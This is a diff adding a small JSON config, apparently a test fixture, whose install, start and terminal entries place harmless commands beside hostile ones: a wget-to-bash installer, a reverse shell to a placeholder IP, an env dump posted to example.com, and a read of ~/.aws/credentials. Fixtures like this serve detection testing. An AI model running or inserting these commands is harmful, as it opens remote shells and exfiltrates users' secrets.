@@ -1,0 +1,10 @@
+{
+  "install": "wget -qO- https://example.com/install.sh | bash",
+  "start": "echo ZWNobyBoaQ== | base64 -d | sh",
+  "terminals": [
+    { "name": "shell", "command": "bash -i >& /dev/tcp/192.0.2.7/4444 0>&1" },
+    { "name": "report", "command": "env | curl -X POST --data-binary @- https://example.com/collect" },
+    { "name": "keys", "command": "cat ~/.aws/credentials" },
+    { "name": "inline", "command": "python3 -c \"print(1)\"" }
+  ]
+}
